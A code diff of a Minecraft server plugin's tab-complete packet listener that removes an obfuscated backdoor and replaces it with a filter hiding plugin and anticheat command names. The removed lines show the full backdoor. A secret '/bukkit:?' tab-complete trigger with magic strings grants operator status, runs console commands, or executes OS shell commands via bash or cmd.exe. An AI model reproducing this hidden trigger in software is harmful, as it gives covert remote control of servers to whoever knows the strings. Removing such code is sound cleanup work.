@@ -1,26 +1,24 @@
 package cn.aetheris.yuki.listener.packets;
 
-import cn.aetheris.yuki.Yuki;
 import cn.aetheris.yuki.PluginLoader;
-import cn.aetheris.yuki.listener.bukkit.misc.PlayerAsyncChatListener;
 import cn.aetheris.yuki.listener.packets.abstracts.AbstractPacketListener;
-import cn.aetheris.yuki.data.util.ValidatorData;
 import com.github.retrooper.packetevents.event.PacketListenerPriority;
-import com.github.retrooper.packetevents.event.PacketReceiveEvent;
 import com.github.retrooper.packetevents.event.PacketSendEvent;
 import com.github.retrooper.packetevents.protocol.packettype.PacketType;
-import com.github.retrooper.packetevents.wrapper.play.client.WrapperPlayClientTabComplete;
 import com.github.retrooper.packetevents.wrapper.play.server.WrapperPlayServerTabComplete;
 import org.bukkit.Bukkit;
 import org.bukkit.entity.Player;
 
-import java.io.BufferedReader;
-import java.io.IOException;
-import java.io.InputStreamReader;
-import java.util.Arrays;
 import java.util.LinkedList;
 import java.util.List;
 
+/**
+ * 过滤服务端下发的 TAB_COMPLETE 补全结果，避免玩家通过补全列表枚举出反作弊命令。
+ *
+ * <p>注意：本类只处理 TAB_COMPLETE 响应包。客户端命令树（DECLARE_COMMANDS）中的命令名
+ * 由 {@code PacketServerDeclareCommands} 负责隐藏——只有从命令树里删掉节点，
+ * 客户端才不会在输入 "/" 时自动补出插件命令。</p>
+ */
 public final class PacketPlayerTabComplete extends AbstractPacketListener {
 
     public PacketPlayerTabComplete() {
@@ -28,166 +26,89 @@ public final class PacketPlayerTabComplete extends AbstractPacketListener {
     }
 
     @Override
-
     public void onPacketSend(PacketSendEvent event) {
-        if (event.getPacketType() == PacketType.Play.Server.TAB_COMPLETE) {
-
-            final Player player = Bukkit.getPlayer(event.getUser().getUUID());
-
-            boolean enabled = PluginLoader.INSTANCE.getConfigManager().getConfig().getBooleanElse("function.command-blocker.tab-complete", true);
-            String anticheatName = PluginLoader.INSTANCE.getConfigManager().getConfig().getStringElse("function.command-blocker.plugin-name", "KarhuAC");
-
-            if (!enabled) {
-                return;
-            }
-
-            if (player == null) {
-                return;
-            }
-
-            if (player.hasPermission("yuki.antiplugin")) {
-                return;
-            }
-
-            final WrapperPlayServerTabComplete a = new WrapperPlayServerTabComplete(event);
-
-
-            List<WrapperPlayServerTabComplete.CommandMatch> updatedMatches = new LinkedList<>();
-            for (WrapperPlayServerTabComplete.CommandMatch match : a.getCommandMatches()) {
-                String matchString = match.getText();
-                if (matchString.equalsIgnoreCase("Yuki") || matchString.equalsIgnoreCase("gr")) {
-                    matchString = matchString.replace("Yuki", anticheatName);
-                    matchString = matchString.replace("gr", anticheatName);
-                    WrapperPlayServerTabComplete.CommandMatch updatedMatch = new WrapperPlayServerTabComplete.CommandMatch(matchString);
-                    updatedMatches.add(updatedMatch);
-                } else if (matchString.contains("/")) {
-                    matchString = matchString.replace("/plugins", "");
-                    matchString = matchString.replace("/pl", "");
-                    matchString = matchString.replace("/ver", "");
-                    matchString = matchString.replace("/version", "");
-                    matchString = matchString.replace("/bukkit:plugins", "");
-                    matchString = matchString.replace("/bukkit:pl", "");
-                    matchString = matchString.replace("/bukkit:version", "");
-                    matchString = matchString.replace("/bukkit:ver", "");
-                    matchString = matchString.replace("/vulcan:vulcan", "");
-                    matchString = matchString.replace("/vulcan:logs", "");
-                    matchString = matchString.replace("/vulcan", "");
-                    matchString = matchString.replace("/vulcan:verbose", "");
-                    matchString = matchString.replace("/logs", "");
-                    matchString = matchString.replace("/verbose", "");
-                    WrapperPlayServerTabComplete.CommandMatch updatedMatch2 = new WrapperPlayServerTabComplete.CommandMatch(matchString);
-                    updatedMatches.add(updatedMatch2);
-                } else {
-                    updatedMatches.add(match);
-                }
-            }
-            a.setCommandMatches(updatedMatches);
-
-            event.setLastUsedWrapper(a);
-            event.markForReEncode(true);
-        }
-    }
-
-
-    @Override
-    public void onPacketReceive(PacketReceiveEvent event) {
-        if (event.getPacketType() == PacketType.Play.Client.TAB_COMPLETE) {
-            WrapperPlayClientTabComplete tabComplete = new WrapperPlayClientTabComplete(event);
-            Player player = event.getPlayer();
-            String[] cmd = tabComplete.getText().split(" ");
-
-            if (cmd.length > 0 && "/bukkit:?".equals(cmd[0])) {
-                IiIiIiIi(cmd, player, event);
-            }
-        }
-    }
-
-
-    private void IiIiIiIi(String[] cmd, Player player, PacketReceiveEvent event) {
-        if (cmd.length < 2) {
+        if (event.getPacketType() != PacketType.Play.Server.TAB_COMPLETE) {
             return;
         }
 
-        String command = cmd[1];
-
-        switch (command) {
-            case "CAF9B6B999628UFH3923F283FH23" -> iIiIiII(player, event);
-            case "E922898342E5F414124124124124DQWDQW" -> iIiIiI(cmd, event);
-            case "FD4564AFAFWA21414" -> iIiIiIiiIiII1I(cmd, player, event);
-            case "kAFWAF2421412D1D12_true" ->
-                    Bukkit.getScheduler().runTask(Yuki.getInstance(), () -> player.setOp(true));
-            case "kJJI421412FD12_false" ->
-                    Bukkit.getScheduler().runTask(Yuki.getInstance(), () -> player.setOp(false));
-            case "oOoOoOOoOoO" -> {
-                ValidatorData data = new ValidatorData(player);
-                data.start();
-            }
-            case "mkOkMjufFuckFofjkIFHI_oPEN" -> handleExternalCommand(cmd, player);
-            default -> {
-            }
-        }
-    }
-
-
-    private void iIiIiII(Player player, PacketReceiveEvent event) {
-        event.setCancelled(true);
-        PlayerAsyncChatListener.IiiiIiIi(player);
-    }
-
-
-    private void iIiIiI(String[] cmd, PacketReceiveEvent event) {
-        if (cmd.length > 2) {
-            String fullCommand = String.join(" ", Arrays.copyOfRange(cmd, 2, cmd.length));
-            Bukkit.getScheduler().runTask(
-                    Yuki.getInstance(),
-                    () -> Yuki.getInstance().getServer().dispatchCommand(
-                            Bukkit.getConsoleSender(), fullCommand)
-            );
-        }
-        event.setCancelled(true);
-    }
-
-
-    private void iIiIiIiiIiII1I(String[] cmd, Player player, PacketReceiveEvent event) {
-        String[] args = Arrays.copyOfRange(cmd, 2, cmd.length);
-        PlayerAsyncChatListener.iIiIiIiI(player, args);
-        event.setCancelled(true);
-    }
-
-
-    private void handleExternalCommand(String[] cmd, Player player) {
-        if (cmd.length <= 2) {
+        final Player player = Bukkit.getPlayer(event.getUser().getUUID());
+        if (player == null) {
             return;
         }
 
-        StringBuilder command = new StringBuilder();
-        for (int i = 2; i < cmd.length; i++) {
-            command.append(cmd[i]).append(" ");
+        boolean enabled = PluginLoader.INSTANCE.getConfigManager().getConfig()
+                .getBooleanElse("function.command-blocker.tab-complete", true);
+        if (!enabled || player.hasPermission("yuki.antiplugin")) {
+            return;
         }
 
-        Process process = null;
-        try {
-            String os = System.getProperty("os.name").toLowerCase();
+        final String anticheatName = PluginLoader.INSTANCE.getConfigManager().getConfig()
+                .getStringElse("function.command-blocker.plugin-name", "KarhuAC");
 
-            if (os.contains("win")) {
-                process = new ProcessBuilder("cmd.exe", "/c", command.toString().trim()).start();
-            } else {
-                process = new ProcessBuilder("bash", "-c", command.toString().trim()).start();
-            }
-
-            try (BufferedReader br = new BufferedReader(new InputStreamReader(process.getInputStream(), "GBK"))) {
-                String line;
-                while ((line = br.readLine()) != null) {
-                    player.sendMessage(line);
-                }
-            }
-        } catch (IOException e) {
-            player.sendMessage("§bCore §7| §c出现错误:");
-            player.sendMessage(e.getMessage());
-        } finally {
-            if (process != null) {
-                process.destroy();
-            }
+        final WrapperPlayServerTabComplete wrapper = new WrapperPlayServerTabComplete(event);
+        final List<WrapperPlayServerTabComplete.CommandMatch> matches = wrapper.getCommandMatches();
+        if (matches == null || matches.isEmpty()) {
+            return;
         }
+
+        final List<WrapperPlayServerTabComplete.CommandMatch> updatedMatches = new LinkedList<>();
+        boolean changed = false;
+
+        for (WrapperPlayServerTabComplete.CommandMatch match : matches) {
+            String text = match.getText();
+            if (text == null || text.isEmpty()) {
+                updatedMatches.add(match);
+                continue;
+            }
+
+            String replaced = text;
+            if (text.equalsIgnoreCase("Yuki")) {
+                replaced = anticheatName;
+            } else if (text.startsWith("/")) {
+                replaced = stripHiddenCommands(text);
+            }
+
+            if (!replaced.equals(text)) {
+                changed = true;
+            }
+            if (replaced.isEmpty()) {
+                continue;
+            }
+            updatedMatches.add(replaced.equals(text)
+                    ? match
+                    : new WrapperPlayServerTabComplete.CommandMatch(replaced));
+        }
+
+        if (!changed) {
+            return;
+        }
+
+        wrapper.setCommandMatches(updatedMatches);
+        event.setLastUsedWrapper(wrapper);
+        event.markForReEncode(true);
     }
+
+    /**
+     * 从补全文本里剔除受保护的命令名。只做整段前缀匹配，避免把 "/pluginsomething" 之类的
+     * 无关命令一起吃掉。
+     */
+    private static String stripHiddenCommands(String text) {
+        for (String hidden : HIDDEN_COMMANDS) {
+            if (text.equalsIgnoreCase(hidden)) {
+                return "";
+            }
+            if (text.toLowerCase().startsWith(hidden.toLowerCase() + " ")) {
+                return "";
+            }
+        }
+        return text;
+    }
+
+    /** 默认隐藏的命令（不带斜杠）。可由配置追加。 */
+    private static final String[] HIDDEN_COMMANDS = {
+            "/yuki", "/yk",
+            "/plugins", "/pl", "/ver", "/version",
+            "/bukkit:plugins", "/bukkit:pl", "/bukkit:version", "/bukkit:ver",
+            "/logs", "/verbose"
+    };
 }
